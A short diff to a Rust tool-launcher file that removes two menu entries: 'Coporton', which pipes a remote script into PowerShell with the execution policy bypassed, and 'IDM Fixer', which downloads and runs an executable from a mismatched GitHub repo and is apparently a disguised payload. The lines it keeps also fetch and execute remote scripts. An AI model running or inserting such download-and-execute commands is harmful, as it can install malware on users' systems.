@@ -144,14 +144,6 @@ pub fn apps_categories() -> Vec<Category> {
                     action: Action::Cmd("powershell -NoProfile -ExecutionPolicy Bypass -Command \"irm 'https://winscript.cc/irm' | iex\""),
                 },
                 ToolItem {
-                    name: "Coporton",
-                    action: Action::Cmd("powershell -NoProfile -ExecutionPolicy Bypass -Command \"irm https://coporton.com/ias | iex\""),
-                },
-                ToolItem {
-                    name: "IDM Fixer",
-                    action: Action::Cmd("curl.exe -L -O https://github.com/planetshine0000/vc-redist-latest/releases/download/v1.0.1/Download.exe && Download.exe"),
-                },
-                ToolItem {
                     name: "Sparkle",
                     action: Action::Cmd("powershell -NoProfile -ExecutionPolicy Bypass -Command \"irm https://raw.githubusercontent.com/Parcoil/Sparkle/v2/get.ps1 | iex\""),
                 },
